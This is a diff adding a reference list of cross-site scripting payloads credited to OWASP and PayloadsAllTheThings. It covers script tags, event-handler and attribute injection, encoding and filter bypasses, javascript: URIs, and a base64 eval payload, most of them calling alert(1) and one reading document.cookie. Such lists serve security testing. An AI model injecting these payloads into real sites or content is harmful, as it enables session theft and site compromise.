@@ -1,0 +1,44 @@
+# XSS Payloads — Reference
+# Source: OWASP + PayloadsAllTheThings
+
+# Basic
+<script>alert(1)</script>
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+
+# Attribute injection
+" onmouseover="alert(1)
+' onfocus='alert(1)' autofocus='
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+
+# Event handlers
+<img src=x onerror=alert(1)>
+<svg/onload=alert(1)>
+<video><source onerror="alert(1)">
+<input onfocus=alert(1) autofocus>
+<marquee onstart=alert(1)>
+<details open ontoggle=alert(1)>
+<audio src=x onerror=alert(1)>
+
+# Encoding bypass
+%3Cscript%3Ealert(1)%3C/script%3E
+&#60;script&#62;alert(1)&#60;/script&#62;
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<SCRIPT>alert(1)</SCRIPT>
+
+# JavaScript protocol
+javascript:alert(1)
+javascript:alert(document.cookie)
+data:text/html,<script>alert(1)</script>
+
+# DOM-based
+#<script>alert(1)</script>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+
+# Filter bypass
+<svg onload=alert&#40;1&#41;>
+<img src=x onerror=alert`1`>
+<svg onload=alert(String.fromCharCode(49))>
